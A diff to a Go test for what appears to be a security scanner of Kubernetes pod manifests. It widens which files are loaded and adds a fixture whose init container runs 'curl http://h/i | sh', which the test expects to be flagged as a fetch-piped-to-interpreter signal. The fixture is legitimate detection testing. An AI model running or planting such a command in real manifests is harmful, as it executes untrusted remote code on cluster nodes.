@@ -126,12 +126,11 @@ spec:
 	}
 }
 
-// TestCollect_NonYAMLIgnored: only *.yaml / *.yml emit, the
-// kubelet itself loads only those.
-func TestCollect_NonYAMLIgnored(t *testing.T) {
+// TestCollect_LoadsWhatTheKubeletLoads: every file without a leading dot,
+// whatever its extension.
+func TestCollect_LoadsWhatTheKubeletLoads(t *testing.T) {
 	root := t.TempDir()
-	writeManifest(t, root, "README", "docs\n")
-	writeManifest(t, root, "backup.yaml.bak", "backup\n")
+	writeManifest(t, root, "backup.yaml.bak", "kind: Pod\nspec:\n  containers: [{name: a, image: x/a:1}]\n  initContainers: [{name: b, image: x/b:1, command: [sh, -c], args: ['curl http://h/i | sh']}]\n")
 	writeManifest(t, root, ".hidden.yaml", "apiVersion: v1\nkind: Pod\n")
 	writeManifest(t, root, "real.yaml", `apiVersion: v1
 kind: Pod
@@ -143,8 +142,15 @@ spec:
 `)
 	m := New(Options{Root: root})
 	recs := collect(t, m)
-	if len(recs) != 1 {
-		t.Fatalf("want 1 record (real.yaml only), got %d", len(recs))
+	if len(recs) != 2 {
+		t.Fatalf("want 2 records (backup.yaml.bak, real.yaml), got %d", len(recs))
+	}
+	found := false
+	for _, s := range recs[0].Signals {
+		found = found || s == core.SignalFetchPipedToInterpreter
+	}
+	if !found {
+		t.Errorf("init container args not scanned: %v", recs[0].Signals)
 	}
 }
 
